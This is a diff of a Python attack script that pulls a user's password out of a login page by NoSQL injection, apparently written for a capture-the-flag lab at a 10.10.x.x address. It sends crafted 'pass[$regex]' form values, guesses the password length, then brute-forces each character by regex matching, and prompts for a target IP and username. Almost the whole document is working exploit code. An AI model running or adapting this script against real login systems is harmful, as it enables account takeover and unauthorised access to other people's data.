@@ -2,6 +2,12 @@ import requests
 from urllib.parse import unquote_plus
 import string
 
+"""
+This script only guesses passwords composed of uppercase letters (A–Z),
+lowercase letters (a–z), and digits (0–9).
+"""
+
+
 # Guessing the password length of the given user in the given URL
 def guess_password_length(url, user):
     headers = {"Content-Type": "application/x-www-form-urlencoded"}
@@ -38,15 +44,6 @@ def guess_password_length(url, user):
     return None
 
 
-# Update the value of key pass[$regex] to find other characters
-def update_new_value(data, value):
-    for i, (k, v) in enumerate(data):
-        if k == 'pass[$regex]':
-            data[i] = (k, value)
-            # print("Updated:", data[i])
-            print("Updated regex to:", data[i][1])
-            break
-
 # Define the ordinal based on the number 
 def ordinal(num):
     # small helper function to turn 1 -> 1st, 2 -> 2nd, 3 -> 3rd, etc.
@@ -70,6 +67,7 @@ def guess_password_char(num, user):
         ("remember", "on")
     ]
 
+    # Looping through each nth position in the given password length
     for n in range(num, 0, -1):
         char_position = (num - n) + 1
         print(f"Trying position length n = {n}  →  Guessing {ordinal(char_position)} character")
@@ -78,6 +76,10 @@ def guess_password_char(num, user):
         dots = '.' * (n - 1)
         # prefix is all characters found so far (empty on first iteration)
         prefix = "".join(password_char)
+        print(f"Updated regex to {prefix}{dots}")
+
+
+        # Guessing password character value inside each nth position
         for ch in chars:
             # Build the regex: prefix + candidate ch + remaining dots
             pattern = rf"^{prefix}{ch}{dots}$"
@@ -103,19 +105,18 @@ def guess_password_char(num, user):
                         break
             if found_for_this_n:
                 break
-        # prepare pass_value for update (prefix now includes the newly found ch if found)
-        prefix = "".join(password_char)
+        # update pass_value
         pass_value = f"{prefix}{dots}"
-        update_new_value(base_data, pass_value)
-
-        # print("Completed n =", n, "found_for_this_n =", found_for_this_n)
-        # print("-" * 40)
+        # Return pass_value after guessing every character in the password 
     return pass_value
 
-url = "http://10.10.134.174/login.php"
-user = input("Enter username: ")
-num = guess_password_length(url, user)
-final_password = guess_password_char(num, user)
-print("-" * 40)
-print(f"{user}'s Password is: {final_password}")
-print("-" * 40)
+# Main program starts from here
+if __name__ == '__main__':
+    target_ip = input("Enter Target IP: ") or "10.10.49.44"
+    url = f"http://{target_ip}/login.php"
+    user = input("Enter username: ") or "admin"
+    num = guess_password_length(url, user)
+    final_password = guess_password_char(num, user)
+    print("-" * 40)
+    print(f"{user}'s Password is: {final_password}")
+    print("-" * 40)
